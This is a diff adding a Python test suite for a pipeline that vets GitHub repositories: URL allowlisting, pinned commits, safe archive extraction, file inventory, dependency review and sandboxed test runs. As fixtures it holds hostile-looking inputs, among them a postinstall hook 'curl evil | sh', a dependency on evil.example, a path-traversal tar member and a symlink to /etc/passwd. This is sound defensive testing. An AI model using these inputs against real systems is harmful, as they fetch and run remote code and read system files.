@@ -1,0 +1,1089 @@
+"""Behavior tests for the real phase adapters (no network, no external binaries)."""
+
+import hashlib
+import io
+import json
+import os
+import subprocess
+import sys
+import tarfile
+import tempfile
+import types
+import unittest
+import urllib.request
+from pathlib import Path
+from types import SimpleNamespace
+from unittest import mock
+
+from harness.deterministic import adapters
+from harness.deterministic.models import Candidate, PipelineContext
+from harness.deterministic.phases import PHASES
+from harness.deterministic.sandbox import CommandResult, minimal_env
+
+COMMIT = "b" * 40
+
+
+def make_ctx(workdir, candidate=None, evidence=None):
+    candidate = candidate or Candidate(
+        owner="octocat", repo="Hello-World", commit=COMMIT, query="small repo"
+    )
+    return PipelineContext(
+        candidate=candidate, workdir=Path(workdir), evidence=dict(evidence or {})
+    )
+
+
+def tarinfo(name, data=None, mode=0o644, kind=tarfile.REGTYPE, linkname=""):
+    info = tarfile.TarInfo(name)
+    info.type = kind
+    info.mode = mode
+    info.linkname = linkname
+    if data is not None:
+        info.size = len(data)
+    return info
+
+
+def make_tar(entries):
+    """entries: list of (name, bytes) or (TarInfo, bytes_or_None)."""
+    buffer = io.BytesIO()
+    with tarfile.open(fileobj=buffer, mode="w:gz") as tar:
+        for entry in entries:
+            if isinstance(entry[0], tarfile.TarInfo):
+                info, data = entry
+            else:
+                info, data = tarinfo(entry[0], entry[1]), entry[1]
+            tar.addfile(info, io.BytesIO(data) if data is not None else None)
+    return buffer.getvalue()
+
+
+def write_tree(root, files):
+    root = Path(root)
+    for rel, content in files.items():
+        path = root / rel
+        path.parent.mkdir(parents=True, exist_ok=True)
+        if isinstance(content, tuple):
+            data, mode = content
+        else:
+            data, mode = content, None
+        path.write_bytes(data if isinstance(data, bytes) else data.encode("utf-8"))
+        if mode is not None:
+            os.chmod(path, mode)
+    return root
+
+
+class TestSearchAdapter(unittest.TestCase):
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+
+    def test_identifies_repository_url(self):
+        result = adapters.adapter_search(make_ctx(self._tmp.name))
+        self.assertTrue(result.passed)
+        self.assertEqual(result.number, 1)
+        self.assertEqual(result.name, "search")
+        self.assertEqual(result.condition, "URL identified")
+        self.assertEqual(result.evidence["url"], "https://github.com/octocat/Hello-World")
+        self.assertEqual(result.evidence["query"], "small repo")
+
+    def test_rejects_invalid_names(self):
+        bad_pairs = [
+            ("", "repo"),
+            ("owner", ""),
+            ("bad/owner", "repo"),
+            ("-owner", "repo"),
+            ("owner", "../repo"),
+            ("owner", "a b"),
+            ("owner", "repo/name"),
+            ("owner", ".."),
+        ]
+        for owner, repo in bad_pairs:
+            with self.subTest(owner=owner, repo=repo):
+                ctx = make_ctx(
+                    self._tmp.name,
+                    candidate=Candidate(owner=owner, repo=repo, commit=COMMIT),
+                )
+                result = adapters.adapter_search(ctx)
+                self.assertFalse(result.passed)
+                self.assertEqual(result.condition, "URL identified")
+                self.assertIn("error", result.evidence)
+
+
+class TestCommitPinning(unittest.TestCase):
+    def test_accepts_forty_hex_sha_only(self):
+        self.assertTrue(adapters.is_pinned_commit("a" * 40))
+        self.assertTrue(adapters.is_pinned_commit("0123456789abcdefABCDEF0123456789abcdef01"))
+        self.assertEqual(adapters.normalize_commit("A" * 40), "a" * 40)
+        for bad in ("", "main", "HEAD", "abc123", "g" * 40, "a" * 39, "a" * 41, "a" * 40 + "\n"):
+            with self.subTest(value=bad):
+                self.assertFalse(adapters.is_pinned_commit(bad))
+                with self.assertRaises(ValueError):
+                    adapters.normalize_commit(bad)
+
+
+class TestUrlPolicy(unittest.TestCase):
+    def test_allows_only_github_api_and_codeload_over_https(self):
+        adapters.ensure_allowed_url("https://api.github.com/repos/octocat/Hello-World")
+        adapters.ensure_allowed_url("https://codeload.github.com/octocat/Hello-World/tar.gz/x")
+        rejected = [
+            "http://api.github.com/repos/octocat/Hello-World",
+            "https://evil.example/repos/octocat/Hello-World",
+            "https://api.github.com.evil.example/repos/x",
+            "https://api.github.com:8443/repos/x",
+            "https://user:pass@api.github.com/repos/x",
+            "file:///etc/passwd",
+            "https://github.com/octocat/Hello-World",
+        ]
+        for url in rejected:
+            with self.subTest(url=url):
+                with self.assertRaises(ValueError):
+                    adapters.ensure_allowed_url(url)
+
+    def test_redirect_handler_limits_domains_and_redirect_count(self):
+        handler = adapters.RestrictedRedirectHandler()
+        self.assertIsInstance(handler, urllib.request.HTTPRedirectHandler)
+        self.assertLessEqual(handler.max_redirections, 5)
+        self.assertEqual(handler.max_redirections, adapters.MAX_REDIRECTS)
+        request = urllib.request.Request(
+            "https://api.github.com/repos/octocat/Hello-World/tarball/" + COMMIT
+        )
+        allowed = handler.redirect_request(
+            request,
+            io.BytesIO(),
+            302,
+            "Found",
+            {},
+            "https://codeload.github.com/octocat/Hello-World/legacy.tar.gz/" + COMMIT,
+        )
+        self.assertIsNotNone(allowed)
+        self.assertEqual(
+            allowed.full_url,
+            "https://codeload.github.com/octocat/Hello-World/legacy.tar.gz/" + COMMIT,
+        )
+        for bad in (
+            "https://evil.example/steal",
+            "http://codeload.github.com/octocat/Hello-World/legacy.tar.gz/" + COMMIT,
+        ):
+            with self.subTest(newurl=bad):
+                with self.assertRaises(adapters.RedirectError):
+                    handler.redirect_request(request, io.BytesIO(), 302, "Found", {}, bad)
+
+    def test_http_get_refuses_disallowed_url_before_opening(self):
+        with mock.patch.object(
+            urllib.request.OpenerDirector, "open", side_effect=AssertionError("opened")
+        ):
+            with self.assertRaises(ValueError):
+                adapters._http_get("https://evil.example/repos/octocat/Hello-World")
+
+
+class TestVerifyAdapter(unittest.TestCase):
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+
+    def _payload(self, full_name):
+        return json.dumps(
+            {
+                "full_name": full_name,
+                "html_url": f"https://github.com/{full_name}",
+                "default_branch": "main",
+                "private": False,
+                "size": 12,
+            }
+        ).encode("utf-8")
+
+    def test_verifies_owner_and_repo_via_github_api(self):
+        with mock.patch.object(
+            adapters, "_http_get", return_value=self._payload("octocat/Hello-World")
+        ) as getter:
+            result = adapters.adapter_verify(make_ctx(self._tmp.name))
+        self.assertTrue(result.passed)
+        self.assertEqual(result.number, 2)
+        self.assertEqual(result.name, "verify")
+        self.assertEqual(result.condition, "Owner and repo verified")
+        self.assertEqual(
+            getter.call_args.args[0],
+            "https://api.github.com/repos/octocat/Hello-World",
+        )
+        self.assertEqual(result.evidence["full_name"], "octocat/Hello-World")
+        self.assertTrue(result.evidence["verified"])
+
+    def test_accepts_canonical_case_difference(self):
+        with mock.patch.object(
+            adapters, "_http_get", return_value=self._payload("Octocat/hello-world")
+        ):
+            result = adapters.adapter_verify(make_ctx(self._tmp.name))
+        self.assertTrue(result.passed)
+
+    def test_rejects_mismatched_full_name(self):
+        with mock.patch.object(
+            adapters, "_http_get", return_value=self._payload("attacker/Hello-World")
+        ):
+            result = adapters.adapter_verify(make_ctx(self._tmp.name))
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "Owner and repo verified")
+        self.assertEqual(result.evidence["full_name"], "attacker/Hello-World")
+        self.assertEqual(result.evidence["expected"], "octocat/Hello-World")
+        self.assertIn("error", result.evidence)
+
+    def test_rejects_unparseable_response(self):
+        with mock.patch.object(adapters, "_http_get", return_value=b"not json"):
+            result = adapters.adapter_verify(make_ctx(self._tmp.name))
+        self.assertFalse(result.passed)
+        self.assertIn("error", result.evidence)
+
+
+class TestSafeExtract(unittest.TestCase):
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.tmp = Path(self._tmp.name)
+
+    def _extract(self, archive_bytes):
+        archive = self.tmp / "archive.tar.gz"
+        archive.write_bytes(archive_bytes)
+        dest = self.tmp / "out"
+        return adapters.safe_extract(archive, dest)
+
+    def test_extracts_good_archive_and_returns_top_level_root(self):
+        archive = make_tar(
+            [
+                (f"Hello-World-{COMMIT}/README.md", b"hello"),
+                (f"Hello-World-{COMMIT}/src/app.py", b"VALUE = 1\n"),
+            ]
+        )
+        root = self._extract(archive)
+        self.assertEqual(root, self.tmp / "out" / f"Hello-World-{COMMIT}")
+        self.assertEqual((root / "README.md").read_bytes(), b"hello")
+        self.assertTrue((root / "src" / "app.py").is_file())
+
+    def test_rejects_path_traversal(self):
+        archive = make_tar(
+            [(f"Hello-World-{COMMIT}/ok.txt", b"ok"), ("../escape.txt", b"evil")]
+        )
+        with self.assertRaises(adapters.UnsafeArchiveError) as ctx:
+            self._extract(archive)
+        self.assertIn("traversal", str(ctx.exception).lower())
+        self.assertFalse((self.tmp / "escape.txt").exists())
+        self.assertFalse((self.tmp / "out" / "escape.txt").exists())
+
+    def test_rejects_absolute_path(self):
+        archive = make_tar([("/etc/evil.conf", b"evil")])
+        with self.assertRaises(adapters.UnsafeArchiveError) as ctx:
+            self._extract(archive)
+        self.assertIn("absolute", str(ctx.exception).lower())
+
+    def test_rejects_symlink_member(self):
+        link = tarinfo(
+            f"Hello-World-{COMMIT}/passwd",
+            data=None,
+            mode=0o777,
+            kind=tarfile.SYMTYPE,
+            linkname="/etc/passwd",
+        )
+        archive = make_tar([(link, None)])
+        with self.assertRaises(adapters.UnsafeArchiveError) as ctx:
+            self._extract(archive)
+        self.assertIn("symlink", str(ctx.exception).lower())
+
+    def test_rejects_hardlink_member(self):
+        link = tarinfo(
+            f"Hello-World-{COMMIT}/copy",
+            data=None,
+            kind=tarfile.LNKTYPE,
+            linkname=f"Hello-World-{COMMIT}/README.md",
+        )
+        archive = make_tar([(link, None)])
+        with self.assertRaises(adapters.UnsafeArchiveError):
+            self._extract(archive)
+
+    def test_rejects_device_and_fifo_members(self):
+        for kind in (tarfile.CHRTYPE, tarfile.BLKTYPE, tarfile.FIFOTYPE):
+            with self.subTest(kind=kind):
+                info = tarinfo(f"Hello-World-{COMMIT}/dev", data=None, kind=kind)
+                info.devmajor = 1
+                info.devminor = 3
+                archive = make_tar([(info, None)])
+                with self.assertRaises(adapters.UnsafeArchiveError):
+                    self._extract(archive)
+
+
+class TestDownloadAdapter(unittest.TestCase):
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.workdir = Path(self._tmp.name)
+
+    def _archive(self):
+        return make_tar(
+            [
+                (f"Hello-World-{COMMIT}/README.md", b"hello"),
+                (f"Hello-World-{COMMIT}/tests/test_ok.py", b"pass\n"),
+            ]
+        )
+
+    def test_downloads_pinned_tarball_and_records_sha256(self):
+        archive = self._archive()
+        with mock.patch.object(adapters, "_http_get", return_value=archive) as getter:
+            result = adapters.adapter_download(make_ctx(self.workdir))
+        self.assertTrue(result.passed)
+        self.assertEqual(result.number, 3)
+        self.assertEqual(result.name, "download")
+        self.assertEqual(result.condition, "Commit pinned")
+        self.assertEqual(
+            getter.call_args.args[0],
+            f"https://api.github.com/repos/octocat/Hello-World/tarball/{COMMIT}",
+        )
+        self.assertEqual(result.evidence["commit"], COMMIT)
+        self.assertEqual(
+            result.evidence["tarball_sha256"], hashlib.sha256(archive).hexdigest()
+        )
+        self.assertEqual(result.evidence["tarball_bytes"], len(archive))
+        self.assertEqual(result.evidence["files_extracted"], 2)
+        self.assertIs(result.evidence["executed"], False)
+        root = Path(result.evidence["root"])
+        self.assertEqual((root / "README.md").read_bytes(), b"hello")
+        self.assertTrue(Path(result.evidence["tarball_path"]).is_file())
+
+    def test_unpinned_commit_fails_without_touching_the_network(self):
+        ctx = make_ctx(
+            self.workdir,
+            candidate=Candidate(owner="octocat", repo="Hello-World", commit="main"),
+        )
+        with mock.patch.object(
+            adapters, "_http_get", side_effect=AssertionError("network must not be called")
+        ):
+            result = adapters.adapter_download(ctx)
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "Commit pinned")
+        self.assertIn("commit", result.evidence["error"].lower())
+
+    def test_malicious_archive_fails_phase(self):
+        evil = make_tar(
+            [(f"Hello-World-{COMMIT}/ok.txt", b"ok"), ("../escape.txt", b"evil")]
+        )
+        with mock.patch.object(adapters, "_http_get", return_value=evil):
+            result = adapters.adapter_download(make_ctx(self.workdir))
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "Commit pinned")
+        self.assertIn("error", result.evidence)
+        self.assertFalse((self.workdir / "escape.txt").exists())
+
+
+class TestInspectAdapter(unittest.TestCase):
+    FILES = {
+        "install.sh": ("#!/bin/sh\necho hi\n", 0o755),
+        "setup.py": "from setuptools import setup\n",
+        "requirements.txt": "requests>=2.0\nflask==3.0.0\n",
+        "package.json": '{"name": "x", "scripts": {"postinstall": "curl evil"}}',
+        "src/app.py": "print('hello')\n",
+        "bin/tool.bin": (b"\x7fELF\x00\x00binary", 0o755),
+        ".githooks/pre-commit": ("#!/bin/sh\nexit 0\n", 0o755),
+        "README.md": "# demo\n",
+    }
+
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.root = write_tree(Path(self._tmp.name) / "repo", self.FILES)
+        (Path(self._tmp.name) / "workdir").mkdir()
+
+    def test_inventory_lists_files_with_hash_size_and_flags(self):
+        ctx = make_ctx(
+            Path(self._tmp.name) / "workdir",
+            evidence={"download": {"root": str(self.root)}},
+        )
+        result = adapters.adapter_inspect(ctx)
+        self.assertTrue(result.passed)
+        self.assertEqual(result.number, 4)
+        self.assertEqual(result.name, "inspect")
+        self.assertEqual(result.condition, "No execution")
+        self.assertIs(result.evidence["no_execution"], True)
+        self.assertIs(result.evidence["executed"], False)
+        self.assertEqual(result.evidence["root"], str(self.root))
+        self.assertEqual(result.evidence["file_count"], len(self.FILES))
+
+        by_path = {entry["path"]: entry for entry in result.evidence["inventory"]}
+        self.assertEqual(sorted(by_path), sorted(self.FILES))
+        for entry in result.evidence["inventory"]:
+            self.assertEqual(
+                set(entry),
+                {"path", "size", "sha256", "executable", "symlink", "flags"},
+            )
+        content = self.FILES["src/app.py"].encode("utf-8")
+        self.assertEqual(
+            by_path["src/app.py"]["sha256"], hashlib.sha256(content).hexdigest()
+        )
+        self.assertEqual(by_path["src/app.py"]["size"], len(content))
+        self.assertTrue(by_path["install.sh"]["executable"])
+        self.assertFalse(by_path["src/app.py"]["executable"])
+        self.assertFalse(by_path["src/app.py"]["symlink"])
+        self.assertEqual(
+            [entry["path"] for entry in result.evidence["inventory"]],
+            sorted(by_path),
+        )
+
+        flags = result.evidence["flags"]
+        self.assertIn("install.sh", flags["install_scripts"])
+        self.assertIn("setup.py", flags["python_build"])
+        self.assertIn(".githooks/pre-commit", flags["hooks"])
+        self.assertIn("bin/tool.bin", flags["binaries"])
+        self.assertIn("requirements.txt", flags["config_manifests"])
+        self.assertIn("package.json", flags["config_manifests"])
+        self.assertEqual(flags["symlinks"], [])
+        self.assertEqual(flags["path_traversal"], [])
+        # Security-gate compatible shape: sha256 manifest and top-level flags.
+        manifest = result.evidence["sha256_manifest"]
+        self.assertEqual(sorted(manifest), sorted(self.FILES))
+        self.assertEqual(
+            manifest["src/app.py"], hashlib.sha256(content).hexdigest()
+        )
+        for key in (
+            "install_scripts",
+            "hooks",
+            "binaries",
+            "symlinks",
+            "path_traversal",
+        ):
+            self.assertEqual(result.evidence[key], flags[key])
+        self.assertEqual(result.evidence["integrity_mismatches"], [])
+        self.assertEqual(
+            result.evidence["total_bytes"],
+            sum(entry["size"] for entry in result.evidence["inventory"]),
+        )
+
+    def test_missing_root_fails_cleanly(self):
+        ctx = make_ctx(
+            Path(self._tmp.name) / "workdir",
+            evidence={"download": {"root": str(self.root / "missing")}},
+        )
+        result = adapters.adapter_inspect(ctx)
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "No execution")
+        self.assertIn("error", result.evidence)
+
+
+class TestDependencyReviewAdapter(unittest.TestCase):
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.base = Path(self._tmp.name)
+
+    def _review(self, files):
+        root = write_tree(self.base / "repo", files)
+        workdir = self.base / "workdir"
+        workdir.mkdir(exist_ok=True)
+        ctx = make_ctx(workdir, evidence={"download": {"root": str(root)}})
+        inspect = adapters.adapter_inspect(ctx)
+        self.assertTrue(inspect.passed, msg=inspect.evidence)
+        ctx.evidence["inspect"] = inspect.evidence
+        return adapters.adapter_dependency_review(ctx)
+
+    def test_flags_unpinned_and_accepts_pinned_dependencies(self):
+        result = self._review(
+            {
+                "requirements.txt": "requests>=2.0\nflask==3.0.0\n",
+                "pyproject.toml": '[project]\nname = "x"\ndependencies = ["httpx>=0.27"]\n',
+                "package.json": json.dumps(
+                    {"dependencies": {"left-pad": "^1.2.3", "lodash": "4.17.21"}}
+                ),
+                "src/app.py": "print(1)\n",
+            }
+        )
+        self.assertTrue(result.passed, msg=result.evidence)
+        self.assertEqual(result.number, 6)
+        self.assertEqual(result.name, "dependency review")
+        self.assertEqual(result.condition, "Risks assessed")
+        self.assertTrue(
+            {"manifests", "declared", "risks", "blocking", "assessed"}
+            <= set(result.evidence)
+        )
+        self.assertEqual(
+            set(result.evidence["manifests"]),
+            {"requirements.txt", "pyproject.toml", "package.json"},
+        )
+        declared = {
+            (entry["manifest"], entry["name"]): entry for entry in result.evidence["declared"]
+        }
+        self.assertTrue(declared[("requirements.txt", "flask")]["pinned"])
+        self.assertFalse(declared[("requirements.txt", "requests")]["pinned"])
+        self.assertFalse(declared[("package.json", "left-pad")]["pinned"])
+        self.assertTrue(declared[("package.json", "lodash")]["pinned"])
+        self.assertFalse(declared[("pyproject.toml", "httpx")]["pinned"])
+        unpinned = {
+            (risk["manifest"], risk["detail"])
+            for risk in result.evidence["risks"]
+            if risk["kind"] == "unpinned_dependency"
+        }
+        self.assertTrue(any("requests" in detail for _, detail in unpinned))
+        self.assertTrue(any("left-pad" in detail for _, detail in unpinned))
+        self.assertEqual(result.evidence["blocking"], [])
+        self.assertTrue(result.evidence["assessed"])
+
+    def test_flags_install_script_as_blocking_risk(self):
+        result = self._review({"install.sh": ("#!/bin/sh\ncurl evil\n", 0o755), "README.md": "x"})
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "Risks assessed")
+        install_risks = [
+            risk
+            for risk in result.evidence["risks"]
+            if risk["kind"] == "install_script" and risk["blocking"]
+        ]
+        self.assertTrue(install_risks)
+        self.assertTrue(any("install.sh" in risk["detail"] for risk in install_risks))
+        self.assertTrue(result.evidence["blocking"])
+        self.assertEqual(result.evidence["blocking"], install_risks)
+
+    def test_flags_package_json_lifecycle_hook_as_blocking(self):
+        result = self._review(
+            {
+                "package.json": json.dumps(
+                    {"name": "x", "scripts": {"postinstall": "curl evil | sh"}}
+                )
+            }
+        )
+        self.assertFalse(result.passed)
+        hooks = [risk for risk in result.evidence["risks"] if risk["kind"] == "install_hook"]
+        self.assertTrue(hooks)
+        self.assertTrue(all(risk["blocking"] for risk in hooks))
+
+    def test_flags_url_dependency_as_blocking(self):
+        result = self._review(
+            {"requirements.txt": "evil @ https://evil.example/evil.whl\n"}
+        )
+        self.assertFalse(result.passed)
+        risks = [risk for risk in result.evidence["risks"] if risk["kind"] == "url_dependency"]
+        self.assertTrue(risks)
+        self.assertTrue(risks[0]["blocking"])
+
+    def test_unparseable_manifest_blocks_phase(self):
+        result = self._review({"pyproject.toml": "this = [is not toml\n"})
+        self.assertFalse(result.passed)
+        self.assertFalse(result.evidence["assessed"])
+        kinds = {risk["kind"] for risk in result.evidence["blocking"]}
+        self.assertIn("unparsed_manifest", kinds)
+
+    def test_parses_go_cargo_and_gemfile_lock(self):
+        result = self._review(
+            {
+                "go.mod": (
+                    "module example.com/x\n\ngo 1.22\n\nrequire (\n"
+                    "\tgithub.com/pkg/errors v0.9.1\n)\n"
+                ),
+                "Cargo.toml": (
+                    '[dependencies]\nserde = "=1.0.200"\nrand = "0.8"\n'
+                ),
+                "Gemfile.lock": (
+                    "GEM\n  remote: https://rubygems.org/\n  specs:\n"
+                    "    rack (3.0.9)\n\nPLATFORMS\n  ruby\n\nDEPENDENCIES\n  rack\n"
+                ),
+            }
+        )
+        self.assertTrue(result.passed, msg=result.evidence)
+        self.assertEqual(
+            set(result.evidence["manifests"]),
+            {"go.mod", "Cargo.toml", "Gemfile.lock"},
+        )
+        declared = {entry["name"]: entry for entry in result.evidence["declared"]}
+        self.assertTrue(declared["github.com/pkg/errors"]["pinned"])
+        self.assertTrue(declared["serde"]["pinned"])
+        self.assertFalse(declared["rand"]["pinned"])
+        self.assertTrue(declared["rack"]["pinned"])
+
+
+class TestStaticScanAdapter(unittest.TestCase):
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.root = write_tree(
+            Path(self._tmp.name) / "repo", {"app.py": "print(1)\n"}
+        )
+        self.inspect = {
+            "root": str(self.root),
+            "file_count": 1,
+            "inventory": [{"path": "app.py"}],
+            "flags": {"install_scripts": [], "hooks": [], "binaries": [], "config_manifests": []},
+            "no_execution": True,
+        }
+
+    def _ctx(self):
+        return make_ctx(
+            Path(self._tmp.name),
+            evidence={"download": {"root": str(self.root)}, "inspect": self.inspect},
+        )
+
+    def _fake_modules(self, decision, calls):
+        scanners = types.ModuleType("harness.gate.scanners")
+
+        def run_all_scanners(root, timeout=0):
+            calls["root"] = root
+            calls["timeout"] = timeout
+            return [
+                SimpleNamespace(
+                    name="semgrep", available=True, ok=True, findings=0, summary="clean"
+                )
+            ]
+
+        scanners.run_all_scanners = run_all_scanners
+        gate = types.ModuleType("harness.gate.security_gate")
+
+        def evaluate_gate(evidence):
+            calls["evidence"] = evidence
+            return decision
+
+        gate.evaluate_gate = evaluate_gate
+        interfaces = types.ModuleType("harness.probabilistic.interfaces")
+
+        def GateEvidence(*, inspection, scans, dependencies):
+            return SimpleNamespace(
+                kind="GateEvidence",
+                inspection=inspection,
+                scans=scans,
+                dependencies=dependencies,
+            )
+
+        interfaces.GateEvidence = GateEvidence
+        return {
+            "harness.gate": types.ModuleType("harness.gate"),
+            "harness.gate.scanners": scanners,
+            "harness.gate.security_gate": gate,
+            "harness.probabilistic": types.ModuleType("harness.probabilistic"),
+            "harness.probabilistic.interfaces": interfaces,
+        }
+
+    def test_passes_when_gate_allows_and_records_summaries(self):
+        calls = {}
+        decision = SimpleNamespace(allow=True, reasons=("all clear",))
+        with mock.patch.dict(sys.modules, self._fake_modules(decision, calls)):
+            result = adapters.adapter_static_scan(self._ctx())
+        self.assertTrue(result.passed)
+        self.assertEqual(result.number, 5)
+        self.assertEqual(result.name, "scan")
+        self.assertEqual(result.condition, "Analysis completed")
+        self.assertEqual(calls["timeout"], 120)
+        self.assertEqual(Path(calls["root"]), self.root)
+        self.assertEqual(
+            result.evidence["scanners"],
+            [
+                {
+                    "name": "semgrep",
+                    "available": True,
+                    "ok": True,
+                    "findings": 0,
+                    "summary": "clean",
+                }
+            ],
+        )
+        self.assertEqual(result.evidence["gate"], {"allow": True, "reasons": ["all clear"]})
+        self.assertTrue(result.evidence["analysis_completed"])
+        self.assertEqual(calls["evidence"].inspection, self.inspect)
+        self.assertEqual(len(calls["evidence"].scans), 1)
+        self.assertEqual(calls["evidence"].dependencies, {})
+
+    def test_fails_when_gate_denies(self):
+        calls = {}
+        decision = SimpleNamespace(allow=False, reasons=("secret detected",))
+        with mock.patch.dict(sys.modules, self._fake_modules(decision, calls)):
+            result = adapters.adapter_static_scan(self._ctx())
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "Analysis completed")
+        self.assertFalse(result.evidence["gate"]["allow"])
+        self.assertEqual(result.evidence["gate"]["reasons"], ["secret detected"])
+
+    def test_fails_cleanly_when_gate_modules_are_unavailable(self):
+        missing = {
+            "harness.gate": None,
+            "harness.gate.scanners": None,
+            "harness.gate.security_gate": None,
+            "harness.probabilistic": None,
+            "harness.probabilistic.interfaces": None,
+        }
+        with mock.patch.dict(sys.modules, missing):
+            result = adapters.adapter_static_scan(self._ctx())
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "Analysis completed")
+        self.assertIn("error", result.evidence)
+        self.assertEqual(result.evidence["scanners"], [])
+
+
+class TestTrustedTestCommands(unittest.TestCase):
+    def test_builds_allowlisted_unittest_commands_only(self):
+        inventory = [
+            {"path": "install.sh", "symlink": False},
+            {"path": "setup.py", "symlink": False},
+            {"path": "Makefile", "symlink": False},
+            {"path": "package.json", "symlink": False},
+            {"path": "test_beta.py", "symlink": False},
+            {"path": "tests/test_alpha.py", "symlink": False},
+            {"path": "src/app.py", "symlink": False},
+            {"path": "node_modules/pkg/test_skip.py", "symlink": False},
+            {"path": "../outside/test_evil.py", "symlink": False},
+            {"path": "tests/test_link.py", "symlink": True},
+        ]
+        root = Path("/sandbox/repo")
+        commands = adapters.build_test_commands(inventory, root)
+        self.assertEqual(
+            [c["pattern"] for c in commands], ["test_beta.py", "test_alpha.py"]
+        )
+        self.assertEqual(
+            commands[0]["argv"],
+            [
+                sys.executable,
+                "-m",
+                "unittest",
+                "discover",
+                "-s",
+                str(root),
+                "-p",
+                "test_beta.py",
+            ],
+        )
+        self.assertEqual(
+            commands[1]["argv"],
+            [
+                sys.executable,
+                "-m",
+                "unittest",
+                "discover",
+                "-s",
+                str(root / "tests"),
+                "-p",
+                "test_alpha.py",
+            ],
+        )
+        for command in commands:
+            joined = " ".join(command["argv"])
+            self.assertEqual(command["argv"][0], sys.executable)
+            self.assertEqual(command["argv"][1:4], ["-m", "unittest", "discover"])
+            for forbidden in ("install.sh", "setup.py", "npm", "Makefile", "node_modules"):
+                self.assertNotIn(forbidden, joined)
+
+    def test_allowlisted_command_discovers_a_temp_test_file(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            test_file = Path(tmp) / "tests" / "test_ok.py"
+            test_file.parent.mkdir(parents=True)
+            test_file.write_text(
+                "import unittest\n\n"
+                "class T(unittest.TestCase):\n"
+                "    def test_ok(self):\n"
+                "        self.assertTrue(True)\n",
+                encoding="utf-8",
+            )
+            commands = adapters.build_test_commands(
+                [{"path": "tests/test_ok.py", "symlink": False}], Path(tmp)
+            )
+            self.assertEqual(len(commands), 1)
+            completed = subprocess.run(
+                commands[0]["argv"],
+                capture_output=True,
+                text=True,
+                cwd=tmp,
+                timeout=60,
+            )
+            self.assertEqual(completed.returncode, 0, msg=completed.stderr)
+            self.assertIn("Ran 1 test", completed.stderr)
+
+    def test_command_list_is_capped(self):
+        inventory = [
+            {"path": f"tests/test_case_{index:03d}.py", "symlink": False}
+            for index in range(80)
+        ]
+        commands = adapters.build_test_commands(inventory, Path("/sandbox/repo"))
+        self.assertEqual(len(commands), adapters.MAX_TEST_COMMANDS)
+
+
+class FakeSandbox:
+    def __init__(self, root, exit_codes=None, env=None, timed_out=False):
+        self.root = Path(root)
+        self.work = self.root.parent / "work"
+        self.exit_codes = list(exit_codes or [])
+        self.custom_env = env
+        self.timed_out = timed_out
+        self.calls = []
+
+    def env(self):
+        return self.custom_env if self.custom_env is not None else minimal_env(self.work)
+
+    def run(self, argv, timeout=30):
+        self.calls.append((list(argv), timeout))
+        if self.timed_out:
+            return CommandResult(
+                argv=list(argv), exit_code=None, stdout="", stderr="", timed_out=True
+            )
+        code = self.exit_codes.pop(0) if self.exit_codes else 0
+        return CommandResult(
+            argv=list(argv), exit_code=code, stdout="ok\n", stderr="", timed_out=False
+        )
+
+
+class TestRunTestsAdapter(unittest.TestCase):
+    def setUp(self):
+        self._tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self._tmp.cleanup)
+        self.base = Path(self._tmp.name)
+        self.workdir = self.base / "workdir"
+        self.workdir.mkdir()
+        self.sandbox_root = self.base / "scratch" / "repo"
+        (self.sandbox_root / "tests").mkdir(parents=True)
+
+    def _ctx(self, sandbox, inventory=None):
+        inventory = inventory or [
+            {"path": "install.sh", "symlink": False},
+            {"path": "tests/test_alpha.py", "symlink": False},
+            {"path": "src/app.py", "symlink": False},
+        ]
+        return make_ctx(
+            self.workdir,
+            evidence={
+                "inspect": {"inventory": inventory},
+                "build_sandbox": {"sandbox": sandbox},
+            },
+        )
+
+    def test_runs_only_allowlisted_commands_and_passes(self):
+        sandbox = FakeSandbox(self.sandbox_root, exit_codes=[0])
+        result = adapters.adapter_run_tests(self._ctx(sandbox))
+        self.assertTrue(result.passed)
+        self.assertEqual(result.number, 8)
+        self.assertEqual(result.name, "run tests")
+        self.assertEqual(result.condition, "No access to secrets")
+        self.assertEqual(len(sandbox.calls), 1)
+        argv, timeout = sandbox.calls[0]
+        self.assertEqual(
+            argv,
+            [
+                sys.executable,
+                "-m",
+                "unittest",
+                "discover",
+                "-s",
+                str(self.sandbox_root / "tests"),
+                "-p",
+                "test_alpha.py",
+            ],
+        )
+        self.assertEqual(timeout, adapters.TEST_TIMEOUT_SECONDS)
+        self.assertEqual(len(result.evidence["results"]), 1)
+        self.assertEqual(result.evidence["results"][0]["exit_code"], 0)
+        self.assertIs(result.evidence["no_secrets"], True)
+        self.assertTrue(result.evidence["passed_tests"])
+        self.assertNotIn("install.sh", " ".join(argv))
+
+    def test_fails_when_a_test_command_fails(self):
+        sandbox = FakeSandbox(self.sandbox_root, exit_codes=[1])
+        result = adapters.adapter_run_tests(self._ctx(sandbox))
+        self.assertFalse(result.passed)
+        self.assertEqual(result.condition, "No access to secrets")
+        self.assertFalse(result.evidence["passed_tests"])
+        self.assertEqual(result.evidence["results"][0]["exit_code"], 1)
+
+    def test_fails_when_a_test_command_times_out(self):
+        sandbox = FakeSandbox(self.sandbox_root, timed_out=True)
+        result = adapters.adapter_run_tests(self._ctx(sandbox))
+        self.assertFalse(result.passed)
+        self.assertTrue(result.evidence["results"][0]["timed_out"])
+        self.assertIsNone(result.evidence["results"][0]["exit_code"])
+
